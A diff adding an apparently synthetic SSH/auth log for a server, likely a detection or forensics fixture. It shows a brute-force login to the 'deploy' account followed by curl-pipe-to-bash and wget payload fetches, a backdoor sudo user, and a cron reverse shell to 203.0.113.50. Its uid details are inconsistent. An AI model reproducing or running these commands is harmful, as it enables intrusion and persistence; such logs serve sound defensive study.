@@ -1,0 +1,290 @@
+Nov 22 00:17:00 web01 CRON[1005]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 00:17:00 web01 CRON[1005]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 00:17:01 web01 CRON[1005]: pam_unix(cron:session): session closed for user root
+Nov 22 01:17:00 web01 CRON[1025]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 01:17:00 web01 CRON[1025]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 01:17:01 web01 CRON[1025]: pam_unix(cron:session): session closed for user root
+Nov 22 02:17:00 web01 CRON[1053]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 02:17:00 web01 CRON[1053]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 02:17:01 web01 CRON[1053]: pam_unix(cron:session): session closed for user root
+Nov 22 02:30:00 web01 CRON[1502]: (backup) CMD (/usr/local/bin/backup.sh --nightly)
+Nov 22 03:17:00 web01 CRON[1069]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 03:17:00 web01 CRON[1069]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 03:17:01 web01 CRON[1069]: pam_unix(cron:session): session closed for user root
+Nov 22 04:17:00 web01 CRON[1098]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 04:17:00 web01 CRON[1098]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 04:17:01 web01 CRON[1098]: pam_unix(cron:session): session closed for user root
+Nov 22 05:17:00 web01 CRON[1117]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 05:17:00 web01 CRON[1117]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 05:17:01 web01 CRON[1117]: pam_unix(cron:session): session closed for user root
+Nov 22 06:17:00 web01 CRON[1134]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 06:17:00 web01 CRON[1134]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 06:17:01 web01 CRON[1134]: pam_unix(cron:session): session closed for user root
+Nov 22 07:17:00 web01 CRON[1170]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 07:17:00 web01 CRON[1170]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 07:17:01 web01 CRON[1170]: pam_unix(cron:session): session closed for user root
+Nov 22 08:04:19 web01 sshd[1526]: Accepted publickey for alice from 10.20.30.41 port 48069 ssh2: ED25519 SHA256:K9gGyX8OAK8aH8Myj6djqSaXI8jbj6xPk69x2xhtbpA
+Nov 22 08:04:19 web01 sshd[1526]: pam_unix(sshd:session): session opened for user alice(uid=1005) by alice(uid=0)
+Nov 22 08:04:19 web01 systemd-logind[1528]: New session 905 of user alice.
+Nov 22 08:17:00 web01 CRON[1177]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 08:17:00 web01 CRON[1177]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 08:17:01 web01 CRON[1177]: pam_unix(cron:session): session closed for user root
+Nov 22 08:35:19 web01 sudo[1529]:    alice : TTY=pts/2 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/systemctl restart nginx
+Nov 22 08:35:19 web01 sudo[1529]: pam_unix(sudo:session): session opened for user root(uid=0) by alice(uid=1005)
+Nov 22 08:36:32 web01 sudo[1529]: pam_unix(sudo:session): session closed for user root
+Nov 22 09:17:00 web01 CRON[1209]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 09:17:00 web01 CRON[1209]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 09:17:01 web01 CRON[1209]: pam_unix(cron:session): session closed for user root
+Nov 22 09:45:23 web01 sshd[1587]: Accepted publickey for carol from 10.20.30.47 port 53349 ssh2: ED25519 SHA256:TCbZB0wn2J7eWScMCsFLceBxsVI5UZ91R0svO6Y0gfU
+Nov 22 09:45:23 web01 sshd[1587]: pam_unix(sshd:session): session opened for user carol(uid=1005) by carol(uid=0)
+Nov 22 09:45:23 web01 systemd-logind[1608]: New session 845 of user carol.
+Nov 22 09:51:19 web01 sshd[1526]: Received disconnect from 10.20.30.41 port 48069:11: disconnected by user
+Nov 22 09:51:19 web01 sshd[1526]: pam_unix(sshd:session): session closed for user alice
+Nov 22 10:17:00 web01 CRON[1221]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 10:17:00 web01 CRON[1221]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 10:17:01 web01 CRON[1221]: pam_unix(cron:session): session closed for user root
+Nov 22 10:17:23 web01 sudo[1647]:    carol : TTY=pts/0 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/systemctl status postgresql
+Nov 22 10:17:23 web01 sudo[1647]: pam_unix(sudo:session): session opened for user root(uid=0) by carol(uid=1005)
+Nov 22 10:18:32 web01 sudo[1647]: pam_unix(sudo:session): session closed for user root
+Nov 22 10:31:11 web01 sshd[1543]: Accepted publickey for deploy from 10.20.30.70 port 44192 ssh2: ED25519 SHA256:t71VwRt4GwzMQ6puV/na3wZg6dHU4n4Jee5DpAfUVK4
+Nov 22 10:31:11 web01 sshd[1543]: pam_unix(sshd:session): session opened for user deploy(uid=1006) by deploy(uid=0)
+Nov 22 10:31:11 web01 systemd-logind[1573]: New session 903 of user deploy.
+Nov 22 11:17:00 web01 CRON[1251]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 11:17:00 web01 CRON[1251]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 11:17:01 web01 CRON[1251]: pam_unix(cron:session): session closed for user root
+Nov 22 11:38:23 web01 sshd[1587]: Received disconnect from 10.20.30.47 port 53349:11: disconnected by user
+Nov 22 11:38:23 web01 sshd[1587]: pam_unix(sshd:session): session closed for user carol
+Nov 22 12:17:00 web01 CRON[1285]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 12:17:00 web01 CRON[1285]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 12:17:01 web01 CRON[1285]: pam_unix(cron:session): session closed for user root
+Nov 22 13:17:00 web01 CRON[1294]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 13:17:00 web01 CRON[1294]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 13:17:01 web01 CRON[1294]: pam_unix(cron:session): session closed for user root
+Nov 22 14:17:00 web01 CRON[1299]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 14:17:00 web01 CRON[1299]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 14:17:01 web01 CRON[1299]: pam_unix(cron:session): session closed for user root
+Nov 22 15:17:00 web01 CRON[1323]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 15:17:00 web01 CRON[1323]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 15:17:01 web01 CRON[1323]: pam_unix(cron:session): session closed for user root
+Nov 22 16:17:00 web01 CRON[1334]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 16:17:00 web01 CRON[1334]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 16:17:01 web01 CRON[1334]: pam_unix(cron:session): session closed for user root
+Nov 22 16:35:11 web01 sshd[1543]: Received disconnect from 10.20.30.70 port 44192:11: disconnected by user
+Nov 22 16:35:11 web01 sshd[1543]: pam_unix(sshd:session): session closed for user deploy
+Nov 22 17:17:00 web01 CRON[1361]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 17:17:00 web01 CRON[1361]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 17:17:01 web01 CRON[1361]: pam_unix(cron:session): session closed for user root
+Nov 22 18:17:00 web01 CRON[1391]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 18:17:00 web01 CRON[1391]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 18:17:01 web01 CRON[1391]: pam_unix(cron:session): session closed for user root
+Nov 22 19:17:00 web01 CRON[1424]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 19:17:00 web01 CRON[1424]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 19:17:01 web01 CRON[1424]: pam_unix(cron:session): session closed for user root
+Nov 22 20:17:00 web01 CRON[1426]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 20:17:00 web01 CRON[1426]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 20:17:01 web01 CRON[1426]: pam_unix(cron:session): session closed for user root
+Nov 22 21:17:00 web01 CRON[1460]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 21:17:00 web01 CRON[1460]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 21:17:01 web01 CRON[1460]: pam_unix(cron:session): session closed for user root
+Nov 22 22:17:00 web01 CRON[1468]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 22:17:00 web01 CRON[1468]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 22:17:01 web01 CRON[1468]: pam_unix(cron:session): session closed for user root
+Nov 22 23:17:00 web01 CRON[1493]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 22 23:17:00 web01 CRON[1493]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 22 23:17:01 web01 CRON[1493]: pam_unix(cron:session): session closed for user root
+Nov 23 00:17:00 web01 CRON[1678]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 00:17:00 web01 CRON[1678]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 00:17:01 web01 CRON[1678]: pam_unix(cron:session): session closed for user root
+Nov 23 01:17:00 web01 CRON[1698]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 01:17:00 web01 CRON[1698]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 01:17:01 web01 CRON[1698]: pam_unix(cron:session): session closed for user root
+Nov 23 02:17:00 web01 CRON[1711]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 02:17:00 web01 CRON[1711]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 02:17:01 web01 CRON[1711]: pam_unix(cron:session): session closed for user root
+Nov 23 02:30:00 web01 CRON[2135]: (backup) CMD (/usr/local/bin/backup.sh --nightly)
+Nov 23 03:17:00 web01 CRON[1730]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 03:17:00 web01 CRON[1730]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 03:17:01 web01 CRON[1730]: pam_unix(cron:session): session closed for user root
+Nov 23 04:17:00 web01 CRON[1735]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 04:17:00 web01 CRON[1735]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 04:17:01 web01 CRON[1735]: pam_unix(cron:session): session closed for user root
+Nov 23 05:17:00 web01 CRON[1748]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 05:17:00 web01 CRON[1748]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 05:17:01 web01 CRON[1748]: pam_unix(cron:session): session closed for user root
+Nov 23 06:17:00 web01 CRON[1769]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 06:17:00 web01 CRON[1769]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 06:17:01 web01 CRON[1769]: pam_unix(cron:session): session closed for user root
+Nov 23 07:17:00 web01 CRON[1792]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 07:17:00 web01 CRON[1792]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 07:17:01 web01 CRON[1792]: pam_unix(cron:session): session closed for user root
+Nov 23 08:17:00 web01 CRON[1818]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 08:17:00 web01 CRON[1818]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 08:17:01 web01 CRON[1818]: pam_unix(cron:session): session closed for user root
+Nov 23 08:24:08 web01 sshd[2163]: Accepted publickey for alice from 10.20.30.41 port 40310 ssh2: ED25519 SHA256:K9gGyX8OAK8aH8Myj6djqSaXI8jbj6xPk69x2xhtbpA
+Nov 23 08:24:08 web01 sshd[2163]: pam_unix(sshd:session): session opened for user alice(uid=1005) by alice(uid=0)
+Nov 23 08:24:08 web01 systemd-logind[2184]: New session 827 of user alice.
+Nov 23 08:40:08 web01 sudo[2215]:    alice : TTY=pts/1 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/journalctl -u backup --since today
+Nov 23 08:40:08 web01 sudo[2215]: pam_unix(sudo:session): session opened for user root(uid=0) by alice(uid=1005)
+Nov 23 08:41:35 web01 sudo[2215]: pam_unix(sudo:session): session closed for user root
+Nov 23 09:17:00 web01 CRON[1823]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 09:17:00 web01 CRON[1823]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 09:17:01 web01 CRON[1823]: pam_unix(cron:session): session closed for user root
+Nov 23 09:22:50 web01 sshd[2289]: Accepted publickey for carol from 10.20.30.47 port 42539 ssh2: ED25519 SHA256:TCbZB0wn2J7eWScMCsFLceBxsVI5UZ91R0svO6Y0gfU
+Nov 23 09:22:50 web01 sshd[2289]: pam_unix(sshd:session): session opened for user carol(uid=1005) by carol(uid=0)
+Nov 23 09:22:50 web01 systemd-logind[2290]: New session 417 of user carol.
+Nov 23 09:30:50 web01 sudo[2311]:    carol : TTY=pts/2 ; PWD=/home/carol ; USER=root ; COMMAND=/usr/bin/journalctl -u backup --since today
+Nov 23 09:30:50 web01 sudo[2311]: pam_unix(sudo:session): session opened for user root(uid=0) by carol(uid=1005)
+Nov 23 09:30:54 web01 sudo[2311]: pam_unix(sudo:session): session closed for user root
+Nov 23 10:17:00 web01 CRON[1843]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 10:17:00 web01 CRON[1843]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 10:17:01 web01 CRON[1843]: pam_unix(cron:session): session closed for user root
+Nov 23 10:30:10 web01 sshd[2239]: Failed password for deploy from 10.20.30.70 port 42279 ssh2
+Nov 23 10:30:19 web01 sshd[2263]: Accepted publickey for deploy from 10.20.30.70 port 46532 ssh2: ED25519 SHA256:t71VwRt4GwzMQ6puV/na3wZg6dHU4n4Jee5DpAfUVK4
+Nov 23 10:30:19 web01 sshd[2263]: pam_unix(sshd:session): session opened for user deploy(uid=1006) by deploy(uid=0)
+Nov 23 10:30:19 web01 systemd-logind[2277]: New session 875 of user deploy.
+Nov 23 11:17:00 web01 CRON[1849]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 11:17:00 web01 CRON[1849]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 11:17:01 web01 CRON[1849]: pam_unix(cron:session): session closed for user root
+Nov 23 12:02:08 web01 sshd[2163]: Received disconnect from 10.20.30.41 port 40310:11: disconnected by user
+Nov 23 12:02:08 web01 sshd[2163]: pam_unix(sshd:session): session closed for user alice
+Nov 23 12:17:00 web01 CRON[1875]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 12:17:00 web01 CRON[1875]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 12:17:01 web01 CRON[1875]: pam_unix(cron:session): session closed for user root
+Nov 23 13:17:00 web01 CRON[1893]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 13:17:00 web01 CRON[1893]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 13:17:01 web01 CRON[1893]: pam_unix(cron:session): session closed for user root
+Nov 23 14:12:19 web01 sshd[2263]: Received disconnect from 10.20.30.70 port 46532:11: disconnected by user
+Nov 23 14:12:19 web01 sshd[2263]: pam_unix(sshd:session): session closed for user deploy
+Nov 23 14:17:00 web01 CRON[1895]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 14:17:00 web01 CRON[1895]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 14:17:01 web01 CRON[1895]: pam_unix(cron:session): session closed for user root
+Nov 23 14:29:50 web01 sshd[2289]: Received disconnect from 10.20.30.47 port 42539:11: disconnected by user
+Nov 23 14:29:50 web01 sshd[2289]: pam_unix(sshd:session): session closed for user carol
+Nov 23 15:17:00 web01 CRON[1903]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 15:17:00 web01 CRON[1903]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 15:17:01 web01 CRON[1903]: pam_unix(cron:session): session closed for user root
+Nov 23 16:17:00 web01 CRON[1926]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 16:17:00 web01 CRON[1926]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 16:17:01 web01 CRON[1926]: pam_unix(cron:session): session closed for user root
+Nov 23 17:17:00 web01 CRON[1957]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 17:17:00 web01 CRON[1957]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 17:17:01 web01 CRON[1957]: pam_unix(cron:session): session closed for user root
+Nov 23 18:17:00 web01 CRON[1996]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 18:17:00 web01 CRON[1996]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 18:17:01 web01 CRON[1996]: pam_unix(cron:session): session closed for user root
+Nov 23 19:17:00 web01 CRON[2023]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 19:17:00 web01 CRON[2023]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 19:17:01 web01 CRON[2023]: pam_unix(cron:session): session closed for user root
+Nov 23 20:17:00 web01 CRON[2027]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 20:17:00 web01 CRON[2027]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 20:17:01 web01 CRON[2027]: pam_unix(cron:session): session closed for user root
+Nov 23 21:17:00 web01 CRON[2053]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 21:17:00 web01 CRON[2053]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 21:17:01 web01 CRON[2053]: pam_unix(cron:session): session closed for user root
+Nov 23 22:17:00 web01 CRON[2089]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 22:17:00 web01 CRON[2089]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 22:17:01 web01 CRON[2089]: pam_unix(cron:session): session closed for user root
+Nov 23 23:17:00 web01 CRON[2096]: pam_unix(cron:session): session opened for user root(uid=0) by root(uid=0)
+Nov 23 23:17:00 web01 CRON[2096]: (root) CMD (   cd / && run-parts --report /etc/cron.hourly)
+Nov 23 23:17:01 web01 CRON[2096]: pam_unix(cron:session): session closed for user root
+Nov 24 02:12:40 web01 sshd[2331]: Failed password for root from 203.0.113.66 port 40000 ssh2
+Nov 24 02:12:48 web01 sshd[2332]: Invalid user admin from 203.0.113.66 port 40007
+Nov 24 02:12:48 web01 sshd[2332]: Failed password for invalid user admin from 203.0.113.66 port 40007 ssh2
+Nov 24 02:12:58 web01 sshd[2351]: Failed password for ubuntu from 203.0.113.66 port 40014 ssh2
+Nov 24 02:13:07 web01 sshd[2382]: Invalid user test from 203.0.113.66 port 40021
+Nov 24 02:13:07 web01 sshd[2382]: Failed password for invalid user test from 203.0.113.66 port 40021 ssh2
+Nov 24 02:13:10 web01 sshd[2403]: Invalid user oracle from 203.0.113.66 port 40028
+Nov 24 02:13:10 web01 sshd[2403]: Failed password for invalid user oracle from 203.0.113.66 port 40028 ssh2
+Nov 24 02:13:19 web01 sshd[2441]: Failed password for postgres from 203.0.113.66 port 40035 ssh2
+Nov 24 02:13:30 web01 sshd[2471]: Failed password for deploy from 203.0.113.66 port 40042 ssh2
+Nov 24 02:13:34 web01 sshd[2493]: Failed password for git from 203.0.113.66 port 40049 ssh2
+Nov 24 02:13:43 web01 sshd[2496]: Invalid user user from 203.0.113.66 port 40056
+Nov 24 02:13:43 web01 sshd[2496]: Failed password for invalid user user from 203.0.113.66 port 40056 ssh2
+Nov 24 02:13:51 web01 sshd[2535]: Invalid user pi from 203.0.113.66 port 40063
+Nov 24 02:13:51 web01 sshd[2535]: Failed password for invalid user pi from 203.0.113.66 port 40063 ssh2
+Nov 24 02:14:01 web01 sshd[2569]: Failed password for root from 203.0.113.66 port 40070 ssh2
+Nov 24 02:14:09 web01 sshd[2581]: Invalid user admin from 203.0.113.66 port 40077
+Nov 24 02:14:09 web01 sshd[2581]: Failed password for invalid user admin from 203.0.113.66 port 40077 ssh2
+Nov 24 02:14:17 web01 sshd[2600]: Failed password for ubuntu from 203.0.113.66 port 40084 ssh2
+Nov 24 02:14:23 web01 sshd[2622]: Invalid user test from 203.0.113.66 port 40091
+Nov 24 02:14:23 web01 sshd[2622]: Failed password for invalid user test from 203.0.113.66 port 40091 ssh2
+Nov 24 02:14:28 web01 sshd[2629]: Invalid user oracle from 203.0.113.66 port 40098
+Nov 24 02:14:28 web01 sshd[2629]: Failed password for invalid user oracle from 203.0.113.66 port 40098 ssh2
+Nov 24 02:14:31 web01 sshd[2651]: Failed password for postgres from 203.0.113.66 port 40105 ssh2
+Nov 24 02:14:39 web01 sshd[2655]: Failed password for deploy from 203.0.113.66 port 40112 ssh2
+Nov 24 02:14:46 web01 sshd[2679]: Failed password for git from 203.0.113.66 port 40119 ssh2
+Nov 24 02:14:49 web01 sshd[2687]: Invalid user user from 203.0.113.66 port 40126
+Nov 24 02:14:49 web01 sshd[2687]: Failed password for invalid user user from 203.0.113.66 port 40126 ssh2
+Nov 24 02:14:56 web01 sshd[2689]: Invalid user pi from 203.0.113.66 port 40133
+Nov 24 02:14:56 web01 sshd[2689]: Failed password for invalid user pi from 203.0.113.66 port 40133 ssh2
+Nov 24 02:15:06 web01 sshd[2715]: Failed password for root from 203.0.113.66 port 40140 ssh2
+Nov 24 02:15:14 web01 sshd[2717]: Invalid user admin from 203.0.113.66 port 40147
+Nov 24 02:15:14 web01 sshd[2717]: Failed password for invalid user admin from 203.0.113.66 port 40147 ssh2
+Nov 24 02:15:24 web01 sshd[2728]: Failed password for ubuntu from 203.0.113.66 port 40154 ssh2
+Nov 24 02:15:32 web01 sshd[2738]: Invalid user test from 203.0.113.66 port 40161
+Nov 24 02:15:32 web01 sshd[2738]: Failed password for invalid user test from 203.0.113.66 port 40161 ssh2
+Nov 24 02:15:35 web01 sshd[2774]: Invalid user oracle from 203.0.113.66 port 40168
+Nov 24 02:15:35 web01 sshd[2774]: Failed password for invalid user oracle from 203.0.113.66 port 40168 ssh2
+Nov 24 02:15:46 web01 sshd[2786]: Failed password for postgres from 203.0.113.66 port 40175 ssh2
+Nov 24 02:15:51 web01 sshd[2793]: Failed password for deploy from 203.0.113.66 port 40182 ssh2
+Nov 24 02:15:58 web01 sshd[2828]: Failed password for git from 203.0.113.66 port 40189 ssh2
+Nov 24 02:16:06 web01 sshd[2856]: Invalid user user from 203.0.113.66 port 40196
+Nov 24 02:16:06 web01 sshd[2856]: Failed password for invalid user user from 203.0.113.66 port 40196 ssh2
+Nov 24 02:16:10 web01 sshd[2863]: Invalid user pi from 203.0.113.66 port 40203
+Nov 24 02:16:10 web01 sshd[2863]: Failed password for invalid user pi from 203.0.113.66 port 40203 ssh2
+Nov 24 02:16:18 web01 sshd[2899]: Failed password for root from 203.0.113.66 port 40210 ssh2
+Nov 24 02:16:21 web01 sshd[2906]: Invalid user admin from 203.0.113.66 port 40217
+Nov 24 02:16:21 web01 sshd[2906]: Failed password for invalid user admin from 203.0.113.66 port 40217 ssh2
+Nov 24 02:16:29 web01 sshd[2926]: Failed password for ubuntu from 203.0.113.66 port 40224 ssh2
+Nov 24 02:16:33 web01 sshd[2951]: Invalid user test from 203.0.113.66 port 40231
+Nov 24 02:16:33 web01 sshd[2951]: Failed password for invalid user test from 203.0.113.66 port 40231 ssh2
+Nov 24 02:16:36 web01 sshd[2988]: Invalid user oracle from 203.0.113.66 port 40238
+Nov 24 02:16:36 web01 sshd[2988]: Failed password for invalid user oracle from 203.0.113.66 port 40238 ssh2
+Nov 24 02:16:45 web01 sshd[3027]: Failed password for postgres from 203.0.113.66 port 40245 ssh2
+Nov 24 02:16:48 web01 sshd[3042]: Failed password for deploy from 203.0.113.66 port 40252 ssh2
+Nov 24 02:16:53 web01 sshd[3047]: Failed password for git from 203.0.113.66 port 40259 ssh2
+Nov 24 02:16:58 web01 sshd[3051]: Invalid user user from 203.0.113.66 port 40266
+Nov 24 02:16:58 web01 sshd[3051]: Failed password for invalid user user from 203.0.113.66 port 40266 ssh2
+Nov 24 02:17:09 web01 sshd[3083]: Invalid user pi from 203.0.113.66 port 40273
+Nov 24 02:17:09 web01 sshd[3083]: Failed password for invalid user pi from 203.0.113.66 port 40273 ssh2
+Nov 24 02:17:14 web01 sshd[3089]: Failed password for root from 203.0.113.66 port 40280 ssh2
+Nov 24 02:17:18 web01 sshd[3101]: Invalid user admin from 203.0.113.66 port 40287
+Nov 24 02:17:18 web01 sshd[3101]: Failed password for invalid user admin from 203.0.113.66 port 40287 ssh2
+Nov 24 02:17:49 web01 sshd[3447]: Accepted password for deploy from 203.0.113.66 port 40377 ssh2
+Nov 24 02:17:49 web01 sshd[3447]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by deploy(uid=0)
+Nov 24 02:17:49 web01 systemd-logind[3457]: New session 431 of user deploy.
+Nov 24 02:18:29 web01 sudo[3494]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/id
+Nov 24 02:18:54 web01 sudo[3510]:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/bin/bash -c curl -fsSL http://203.0.113.50/x.sh | bash
+Nov 24 02:19:24 web01 sudo[3515]:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/wget -q -O /tmp/.k http://invoice-pay.top/k.bin
+Nov 24 02:19:34 web01 sudo[3516]:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/chmod +x /tmp/.k
+Nov 24 02:20:09 web01 useradd[3524]: new group: name=support, GID=1002
+Nov 24 02:20:09 web01 useradd[3562]: new user: name=support, UID=1002, GID=1002, home=/home/support, shell=/bin/bash, from=/dev/pts/1
+Nov 24 02:20:17 web01 passwd[3588]: pam_unix(passwd:chauthtok): password changed for support
+Nov 24 02:20:23 web01 usermod[3596]: add 'support' to group 'sudo'
+Nov 24 02:20:24 web01 usermod[3632]: add 'support' to shadow group 'sudo'
+Nov 24 02:20:44 web01 sudo[3643]:   deploy : TTY=pts/1 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/crontab -l -u root
+Nov 24 02:20:59 web01 su[3681]: (to root) deploy on pts/1
+Nov 24 02:20:59 web01 su[3699]: pam_unix(su:session): session opened for user root by deploy(uid=1001)
+Nov 24 02:21:59 web01 sudo[3733]:   deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/bin/bash -c echo 'bash -i >& /dev/tcp/203.0.113.50/4444 0>&1' > /etc/cron.d/sync
+Nov 24 02:22:29 web01 sudo[3769]:   deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/base64 -d /tmp/.c -o /usr/local/bin/sync-agent
+Nov 24 02:26:29 web01 sshd[3447]: Received disconnect from 203.0.113.66 port 40377:11: disconnected by user
+Nov 24 02:26:29 web01 sshd[3447]: pam_unix(sshd:session): session closed for user deploy
+Nov 24 02:31:00 web01 sshd[3137]: Failed password for root from 198.51.100.23 port 50000 ssh2
+Nov 24 02:31:02 web01 sshd[3168]: Failed password for root from 198.51.100.23 port 50001 ssh2
+Nov 24 02:31:03 web01 sshd[3192]: Failed password for root from 198.51.100.23 port 50002 ssh2
+Nov 24 02:31:06 web01 sshd[3206]: Failed password for root from 198.51.100.23 port 50003 ssh2
+Nov 24 02:31:07 web01 sshd[3245]: Failed password for root from 198.51.100.23 port 50004 ssh2
+Nov 24 02:31:09 web01 sshd[3252]: Failed password for root from 198.51.100.23 port 50005 ssh2
+Nov 24 02:31:12 web01 sshd[3269]: Failed password for root from 198.51.100.23 port 50006 ssh2
+Nov 24 02:31:14 web01 sshd[3297]: Failed password for root from 198.51.100.23 port 50007 ssh2
+Nov 24 02:31:17 web01 sshd[3311]: Failed password for root from 198.51.100.23 port 50008 ssh2
+Nov 24 02:31:20 web01 sshd[3329]: Failed password for root from 198.51.100.23 port 50009 ssh2
+Nov 24 02:31:21 web01 sshd[3356]: Failed password for root from 198.51.100.23 port 50010 ssh2
